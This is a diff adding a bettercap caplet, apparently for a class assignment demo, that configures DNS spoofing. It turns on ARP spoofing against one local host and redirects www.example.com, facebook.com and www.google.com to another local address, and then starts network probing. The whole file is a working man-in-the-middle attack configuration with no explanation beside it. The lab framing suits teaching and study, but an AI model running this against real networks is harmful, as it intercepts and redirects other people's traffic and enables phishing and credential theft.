@@ -1,0 +1,11 @@
+# DNS Spoofing Caplet - Pradhan Assignment Demo
+
+set arp.spoof.targets 192.168.1.89
+arp.spoof on
+
+set dns.spoof.domains www.example.com,facebook.com,www.google.com
+set dns.spoof.address 192.168.1.67
+dns.spoof on
+
+net.probe on
+
